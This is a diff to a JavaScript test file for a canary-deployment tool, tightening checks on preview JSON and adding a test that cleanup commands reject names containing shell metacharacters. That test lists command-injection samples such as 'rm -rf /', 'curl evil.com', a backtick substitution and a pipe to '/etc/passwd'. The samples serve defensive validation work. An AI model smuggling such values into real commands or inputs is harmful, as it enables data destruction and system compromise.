@@ -11,7 +11,6 @@ import {
   parsePreviewJson,
   validateCanaryConfig,
 } from "./canary-preview.mjs";
-
 const root = join(dirname(fileURLToPath(import.meta.url)), "..");
 const canary = readFileSync(join(root, "wrangler.canary.toml"), "utf8");
 
@@ -102,19 +101,34 @@ test("#393: parsePreviewJson fails closed on missing fields", () => {
     '{"preview_url": "not-a-url"}',
     "not json at all",
     '{"preview_url": "https://evil.example.com"}',
+    // Missing preview_id and deployment_id must also fail (#393 review)
+    '{"preview_url": "https://staging-bica-canary.appelgriebsch.workers.dev"}',
+    '{"preview_url": "https://staging-bica-canary.appelgriebsch.workers.dev", "preview_id": "abc"}',
+    '{"preview_url": "https://staging-bica-canary.appelgriebsch.workers.dev", "deployment_id": "dep"}',
+    '{"preview_url": "https://staging-bica-canary.appelgriebsch.workers.dev", "preview_id": "", "deployment_id": "dep"}',
+    '{"preview_url": "https://staging-bica-canary.appelgriebsch.workers.dev", "preview_id": "abc", "deployment_id": ""}',
   ]) {
-    assert.throws(() => parsePreviewJson(bad), /preview/i, bad);
+    assert.throws(() => parsePreviewJson(bad), /preview|deployment/i, bad);
   }
 });
 
 test("#393: parsePreviewJson only accepts workers.dev preview URLs", () => {
   const json = JSON.stringify({
+    preview_id: "abc123",
     preview_url: "https://staging-bica-canary.appelgriebsch.workers.dev",
+    deployment_id: "deploy-456",
   });
   const result = parsePreviewJson(json);
   assert.match(result.url, /^https:\/\/[a-z0-9][a-z0-9.-]*\.workers\.dev$/);
   assert.throws(
-    () => parsePreviewJson(JSON.stringify({ preview_url: "https://bica.appelgriebsch.org" })),
+    () =>
+      parsePreviewJson(
+        JSON.stringify({
+          preview_id: "abc123",
+          preview_url: "https://bica.appelgriebsch.org",
+          deployment_id: "deploy-456",
+        }),
+      ),
     /workers\.dev/,
   );
 });
@@ -134,6 +148,24 @@ test("#393: cleanupCommands never targets production resources", () => {
   assert.doesNotMatch(all, /bica-production/);
   assert.doesNotMatch(all, /bica-staging/);
   assert.doesNotMatch(all, /--env production\b/);
+});
+
+test("#393: cleanupCommands rejects names with shell metacharacters", () => {
+  for (const bad of [
+    { workerName: "bica-canary; rm -rf /", previewName: "staging" },
+    { workerName: "bica-canary", previewName: "staging && curl evil.com" },
+    { workerName: "bica`id`", previewName: "staging" },
+    { workerName: "bica-canary", previewName: "staging|tee /etc/passwd" },
+    { workerName: "bica canary", previewName: "staging" },
+    { workerName: "", previewName: "staging" },
+    { workerName: "bica-canary", previewName: "" },
+  ]) {
+    assert.throws(
+      () => cleanupCommands(bad),
+      /invalid|refusing/i,
+      JSON.stringify(bad),
+    );
+  }
 });
 
 test("#393: CANARY_SECRET_NAMES lists names only, never values", () => {
